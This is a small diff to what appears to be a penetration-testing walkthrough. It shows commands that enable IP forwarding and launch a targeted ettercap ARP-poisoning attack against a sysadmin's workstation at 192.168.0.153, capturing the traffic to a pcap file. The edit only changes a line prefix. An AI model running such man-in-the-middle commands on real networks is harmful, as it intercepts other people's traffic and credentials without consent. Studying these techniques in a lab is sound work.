@@ -92,4 +92,4 @@ Let's set an ARP Prerouting attack, and redirect the sysadmin workstation to our
 >echo 1 > /proc/sys/net/ipv4/ip_forward
 
 //Launch the targeted ARP poisoning against 192.168.0.153
-&&ettercap -T -q -w dump-session.pcap -p -M arp:remote /192.168.0.254// /192.168.0.153//
+>ettercap -T -q -w dump-session.pcap -p -M arp:remote /192.168.0.254// /192.168.0.153//
